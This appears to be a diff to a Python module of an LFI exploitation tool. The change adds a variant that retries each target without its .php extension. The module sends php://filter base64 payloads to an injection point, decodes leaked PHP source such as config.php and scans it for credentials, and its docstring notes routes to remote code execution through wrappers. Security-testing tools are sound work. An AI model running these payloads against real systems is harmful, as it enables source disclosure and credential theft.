@@ -4,7 +4,7 @@ PHP wrapper techniques.
 PHP stream wrappers turn a plain file-read primitive into much more:
 
 * ``php://filter`` with a base64 encoder reads *source code* that would
-  otherwise be executed — the classic way to exfiltrate ``config.php`` and
+  otherwise be executed - the classic way to exfiltrate ``config.php`` and
   hunt for credentials.
 * ``data://``, ``php://input`` and ``expect://`` can turn inclusion into
   remote code execution when ``allow_url_include`` (or ``expect``) is enabled.
@@ -40,6 +40,14 @@ _SOURCE_TARGETS = [
 ]
 
 
+def _with_and_without_extension(targets: List[str]) -> List[str]:
+    """Each target, then each again without .php for apps that append it
+    themselves (include($page . '.php')), where resource=config.php would
+    become config.php.php."""
+    bare = [t[: -len(".php")] for t in targets if t.endswith(".php")]
+    return targets + bare
+
+
 def _echo_marker() -> str:
     return "LFIMX" + secrets.token_hex(4)
 
@@ -64,7 +72,7 @@ class WrapperSourceTechnique(Technique):
 
     def run(self, ctx: TechniqueContext) -> Iterator[Finding]:
         log = ctx.logger
-        for target in _SOURCE_TARGETS:
+        for target in _with_and_without_extension(_SOURCE_TARGETS):
             payload = f"php://filter/convert.base64-encode/resource={target}"
             resp = ctx.point.send(ctx.client, payload)
             if not resp.ok or resp.status_code != 200:
@@ -82,7 +90,7 @@ class WrapperSourceTechnique(Technique):
             creds = self._sniff_secrets(decoded)
             yield Finding(
                 technique=self.name,
-                title=f"PHP source disclosure — {target}",
+                title=f"PHP source disclosure - {target}",
                 severity=Severity.HIGH if not creds else Severity.CRITICAL,
                 confidence=0.9,
                 url=resp.url or ctx.point.url,
